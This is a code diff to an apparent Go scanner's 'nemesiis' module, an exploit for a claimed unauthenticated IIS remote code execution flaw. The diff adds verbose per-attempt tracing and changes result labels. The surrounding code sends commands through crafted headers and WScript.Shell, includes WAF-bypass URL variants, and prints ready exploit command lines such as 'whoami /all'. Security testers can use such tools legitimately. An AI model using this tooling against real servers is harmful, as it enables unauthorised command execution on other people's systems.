@@ -246,12 +246,6 @@ type nemesOptions struct {
 	execMode    string   // temp (two-request %TEMP%) | shell (one-request WScript.Shell)
 	urlStyle    string   // plain | case | backslash | combo | sweep (WAF bypass variants)
 	stopOnFirst bool
-	// Target progress: 1-based index and total count when running against several
-	// targets (-l / @file / stdin). Used to prefix the live status-bar "nemesiis"
-	// phase with "target N/M" so a bulk run shows where it is. Both zero = single
-	// target; omit the prefix.
-	targetIdx   int
-	targetTotal int
 }
 
 // nemesURLStyles lists the URL-shape variants used when urlStyle="sweep": each
@@ -953,7 +947,9 @@ func nemesCheck(st *httpStats, target string, o nemesOptions) nemesCheckResult {
 			}
 			res.tried++
 			status, head, payload, err := nemesSend(st, target, path, nil)
+			traceLabel := styleTag + " " + nemesShortTarget(targetRel, o)
 			if err != nil {
+				nemesTrace(idx, total, traceLabel, path, "ERR: "+err.Error(), nil)
 				netFails++
 				if netFails >= 3 {
 					res.topStatus = err.Error()
@@ -961,6 +957,7 @@ func nemesCheck(st *httpStats, target string, o nemesOptions) nemesCheckResult {
 				}
 				continue
 			}
+			nemesTrace(idx, total, traceLabel, path, status, payload)
 			netFails = 0
 			text := string(payload)
 			res.lastBody = text
@@ -1006,13 +1003,16 @@ func nemesCheckCSharp(st *httpStats, target string, o nemesOptions) nemesCheckRe
 		}
 		res.tried++
 		status, _, payload, err := nemesSend(st, target, path, nil)
+		traceLabel := "csharp " + nemesShortTarget(targetRel, o)
 		if err != nil {
+			nemesTrace(i+1, total, traceLabel, path, "ERR: "+err.Error(), nil)
 			netFails++
 			if netFails >= 3 {
 				return nemesCheckFinalise(res, counts)
 			}
 			continue
 		}
+		nemesTrace(i+1, total, traceLabel, path, status, payload)
 		netFails = 0
 		res.lastBody = string(payload)
 		counts[status]++
@@ -1161,7 +1161,9 @@ func nemesExec(st *httpStats, target string, o nemesOptions, command string, rea
 				continue
 			}
 			status1, _, payload1, err := nemesSend(st, target, spawnPath, map[string]string{m.cmdHdr: cmdline})
+			traceLabel := styleTag + " " + nemesShortTarget(targetRel, o)
 			if err != nil {
+				nemesTrace(idx, total, traceLabel+" (spawn)", spawnPath, "ERR: "+err.Error(), nil)
 				netFails++
 				res.status = err.Error()
 				if netFails >= 3 {
@@ -1169,6 +1171,7 @@ func nemesExec(st *httpStats, target string, o nemesOptions, command string, rea
 				}
 				continue
 			}
+			nemesTrace(idx, total, traceLabel+" (spawn)", spawnPath, status1, payload1)
 			netFails = 0
 			res.status = status1
 			res.lastBody = string(payload1)
@@ -1249,7 +1252,9 @@ func nemesExecShell(st *httpStats, target string, o nemesOptions, command string
 				continue
 			}
 			status, _, payload, err := nemesSend(st, target, path, map[string]string{m.shellHdr: command})
+			traceLabel := styleTag + " " + nemesShortTarget(targetRel, o)
 			if err != nil {
+				nemesTrace(idx, total, traceLabel, path, "ERR: "+err.Error(), nil)
 				netFails++
 				res.status = err.Error()
 				if netFails >= 3 {
@@ -1257,6 +1262,7 @@ func nemesExecShell(st *httpStats, target string, o nemesOptions, command string
 				}
 				continue
 			}
+			nemesTrace(idx, total, traceLabel, path, status, payload)
 			netFails = 0
 			res.status = status
 			res.lastBody = string(payload)
@@ -1309,7 +1315,9 @@ func nemesExecPsi(st *httpStats, target string, o nemesOptions, command string) 
 				continue
 			}
 			status, _, payload, err := nemesSend(st, target, path, map[string]string{m.shellHdr: command})
+			traceLabel := styleTag + " " + nemesShortTarget(targetRel, o)
 			if err != nil {
+				nemesTrace(idx, total, traceLabel, path, "ERR: "+err.Error(), nil)
 				netFails++
 				res.status = err.Error()
 				if netFails >= 3 {
@@ -1317,6 +1325,7 @@ func nemesExecPsi(st *httpStats, target string, o nemesOptions, command string) 
 				}
 				continue
 			}
+			nemesTrace(idx, total, traceLabel, path, status, payload)
 			netFails = 0
 			res.status = status
 			res.lastBody = string(payload)
@@ -1375,7 +1384,9 @@ func nemesExecStage(st *httpStats, target string, o nemesOptions, command string
 				continue
 			}
 			status, _, payload, err := nemesSend(st, target, path, map[string]string{m.shellHdr: command})
+			traceLabel := styleTag + " " + nemesShortTarget(targetRel, o)
 			if err != nil {
+				nemesTrace(idx, total, traceLabel, path, "ERR: "+err.Error(), nil)
 				netFails++
 				res.status = err.Error()
 				if netFails >= 3 {
@@ -1383,6 +1394,7 @@ func nemesExecStage(st *httpStats, target string, o nemesOptions, command string
 				}
 				continue
 			}
+			nemesTrace(idx, total, traceLabel, path, status, payload)
 			netFails = 0
 			res.status = status
 			res.lastBody = string(payload)
@@ -1420,41 +1432,47 @@ func nemesExecBody(kind string, o nemesOptions, m *nemesMarks, nonce string) str
 }
 
 // nemesProgressSet updates the live status bar: phase ("nemesiis"), queue position
-// ("[done/total]") and the directory slot (the family + short landing). done/total
-// let the bar render the familiar "[7/66]" counter alongside the request rate.
-// Uses the public setPhase/setDir/setQueue API, which handles --parallel and
-// no-TTY/-q cases correctly (becomes a no-op when the bar is inactive).
-// Reads the current scan's target idx/total from nemesCurrentTarget so the bar
-// also shows "target 3/10" between URLs under -l / @file / stdin.
+// ("[done/total]") for the CANDIDATE sweep (not the target list — that's already
+// visible in the per-host header as "[N/M]"), and the directory slot (family +
+// short landing). Uses the public setPhase/setDir/setQueue API, which handles
+// --parallel and no-TTY/-q cases correctly (becomes a no-op when the bar is
+// inactive).
 func nemesProgressSet(done, total int, family, short string) {
-	phase := "nemesiis"
-	if idx, tot := nemesCurrentTarget(); tot > 1 {
-		phase = fmt.Sprintf("nemesiis target %d/%d", idx, tot)
-	}
-	progress.setPhase(phase)
+	progress.setPhase("nemesiis")
 	progress.setQueue(done, total)
 	progress.setDir(family + ": " + short)
 }
 
-// nemesTarget* track the running target's position across the --nemesiis loop so
-// nemesProgressSet can prefix the status-bar phase without threading extra args
-// through every exec path. One scan loop at a time → a plain var is enough.
-var (
-	nemesTargetMu  sync.Mutex
-	nemesTargetI   int
-	nemesTargetTot int
-)
-
-func nemesSetCurrentTarget(idx, total int) {
-	nemesTargetMu.Lock()
-	nemesTargetI, nemesTargetTot = idx, total
-	nemesTargetMu.Unlock()
-}
-
-func nemesCurrentTarget() (int, int) {
-	nemesTargetMu.Lock()
-	defer nemesTargetMu.Unlock()
-	return nemesTargetI, nemesTargetTot
+// nemesTrace prints one per-candidate line under -v, so an operator can watch
+// each attempt go out and diagnose a specific candidate (which WinSxS build is
+// serving what, which response body carried what text). -v 1 keeps the body to
+// 80 chars; -v 2 raises it to ~400 and adds the full URL path.
+//
+// Lives on stdout via printHuman so it participates in --parallel host-buffering;
+// a no-op when args.Output != "human" (JSON/ndjson/csv modes are machine-parsed
+// anyway and already have the per-candidate data inline when they need it).
+func nemesTrace(idx, total int, label, path, status string, body []byte) {
+	if args.Verbosity == 0 || args.Output != "human" {
+		return
+	}
+	bodyLimit := 80
+	if args.Verbosity > 1 {
+		bodyLimit = 400
+	}
+	// Collapse body whitespace so a multi-line HTML error doesn't blow the terminal.
+	preview := strings.Join(strings.Fields(string(body)), " ")
+	if len(preview) > bodyLimit {
+		preview = preview[:bodyLimit] + "…"
+	}
+	head := fmt.Sprintf("    %s [%d/%d] %s -> %s",
+		color.HiBlackString("[v]"), idx, total, label, status)
+	if args.Verbosity > 1 {
+		head += "  path=" + path
+	}
+	if preview != "" {
+		head += "  " + color.HiBlackString("body=%q", preview)
+	}
+	printHuman(head)
 }
 
 // nemesDiagnose turns a common failure into an actionable hint.
@@ -1581,19 +1599,15 @@ func runNemesIIS(urls []string, st *httpStats) {
 
 	total := len(targets)
 	for i, target := range targets {
-		nemesSetCurrentTarget(i+1, total) // feeds the status-bar "target N/M" prefix
-		run := o
-		run.targetIdx, run.targetTotal = i+1, total
 		switch {
 		case args.NemesShell:
-			nemesRunShellTarget(st, target, run)
+			nemesRunShellTarget(st, target, o)
 		case command != "":
-			nemesRunExecTarget(st, target, run, command, i+1, total)
+			nemesRunExecTarget(st, target, o, command, i+1, total)
 		default:
-			nemesRunCheckTarget(st, target, run, i+1, total)
+			nemesRunCheckTarget(st, target, o, i+1, total)
 		}
 	}
-	nemesSetCurrentTarget(0, 0) // reset so a later single-target run shows no prefix
 }
 
 // nemesTargetTag renders a "[i/N]" prefix for the header and status bar when the
@@ -1629,7 +1643,7 @@ func nemesRunCheckTarget(st *httpStats, target string, o nemesOptions, idx, tota
 		if machine == "" {
 			machine = "(body rewritten / csharp has no machine channel)"
 		}
-		printHuman(color.New(color.FgHiRed, color.Bold).Sprintf("    [!! VULNERABLE] unauthenticated RCE confirmed via %s, machine=%s", hitTechnique, machine))
+		printHuman(color.New(color.FgHiRed, color.Bold).Sprintf("    [VULNERABLE] unauthenticated RCE confirmed via %s, machine=%s", hitTechnique, machine))
 		if res.landing != "" {
 			printHuman(color.HiBlackString("    landed via %s (channel: %s)", res.landing, res.via))
 		}
@@ -1660,7 +1674,7 @@ func nemesRunExecTarget(st *httpStats, target string, o nemesOptions, command st
 	printHuman(color.HiBlackString("    command: %s", command))
 	res := nemesExec(st, target, o, command, 3, 500*time.Millisecond)
 	if res.ok {
-		printHuman(color.New(color.FgHiRed, color.Bold).Sprint("    [!! RCE] command executed:"))
+		printHuman(color.New(color.FgHiRed, color.Bold).Sprint("    [RCE] command executed:"))
 		if res.stdout != "" {
 			printHuman(res.stdout)
 		}
@@ -1866,7 +1880,7 @@ func nemesIISAuto(rawurl string, st *httpStats) {
 	if args.Output == "human" {
 		tag := color.New(color.FgHiRed, color.Bold).Sprint("[NEMESIIS RCE] ")
 		printHumanFooter(tag, u.Host)
-		printHumanFooter(color.HiRedString("    [!! CVE-2026-142748] unauthenticated RCE CONFIRMED (technique=%s), machine=%s (landed via %s)", hitTechnique, machine, hit.landing))
+		printHumanFooter(color.HiRedString("    [VULNERABLE CVE-2026-142748] unauthenticated RCE CONFIRMED (technique=%s), machine=%s (landed via %s)", hitTechnique, machine, hit.landing))
 		exploit := fmt.Sprintf("    exploit:  shortscan --nemesiis --cmd \"whoami /all\" %s", base)
 		if hitTechnique == "csharp" {
 			exploit = fmt.Sprintf("    exploit:  shortscan --nemesiis --nemesiis-technique csharp --nemesiis-exec shell --cmd \"whoami\" %s", base)
